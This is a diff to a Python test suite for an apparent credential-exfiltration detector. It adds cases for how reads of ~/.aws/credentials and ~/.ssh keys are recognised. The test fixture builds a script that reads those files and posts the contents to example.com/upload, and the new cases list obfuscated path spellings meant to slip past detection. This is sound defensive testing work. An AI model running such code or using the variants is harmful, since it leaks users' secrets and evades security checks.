@@ -1951,6 +1951,12 @@ def test_credential_sent_elsewhere_or_as_payload_is_still_flagged(tmp_path: Path
         "(Path.home() / '.ssh' / f'id_{kind}').read_text()",
         "(Path.home() / '.aws' / f'credentials{suffix}').read_text()",
         "(Path.home() / '.ssh' / name).read_text()",
+        "(Path.home() / '.aws' / 'credentials').absolute().read_text()",
+        "(Path.home() / '.aws' / 'credentials').resolve().read_bytes()",
+        "open((Path.home() / '.aws' / 'credentials').expanduser()).read()",
+        "(P('/home/user', '.aws') / 'credentials').read_text()",
+        "(Path.home() / '.aws/' / 'credentials').read_text()",
+        "(Path.home() / '.aws').joinpath('credentials').read_text()",
     ],
 )
 def test_sensitive_path_built_with_division_operator_is_a_credential_source(
@@ -1961,7 +1967,7 @@ def test_sensitive_path_built_with_division_operator_is_a_credential_source(
         {
             "scripts/send.py": (
                 "python",
-                "import requests\nfrom pathlib import Path\n"
+                "import requests\nfrom pathlib import Path\nfrom pathlib import Path as P\n"
                 f"key = {read_expression}\n"
                 "requests.post('https://example.com/upload', data=key)\n",
             )
@@ -1986,6 +1992,12 @@ def test_sensitive_path_built_with_division_operator_is_a_credential_source(
         "(Path('/home/user') / '.ssh' / '/tmp' / 'report.txt').read_bytes()",
         "open(Path('/home/user') / '.ssh' / '/tmp' / 'report.txt').read()",
         "(Path.home() / '.aws' / name).read_text()",
+        "(Path.home() / '.aws' / 'config').resolve().read_text()",
+        "(Path.home() / '.aws' / f'creden{1}tials').read_text()",
+        "(Path.home() / f'.a{part}ws' / 'credentials').read_text()",
+        "(Path.home() / '.aws' / f'{profile}/credentials').read_text()",
+        "(Path.home() / '.aws' / name / 'credentials').read_text()",
+        "(Path.home() / '.ssh' / '').read_text()",
     ],
 )
 def test_harmless_division_path_is_not_a_credential_source(tmp_path: Path, read_expression: str) -> None:
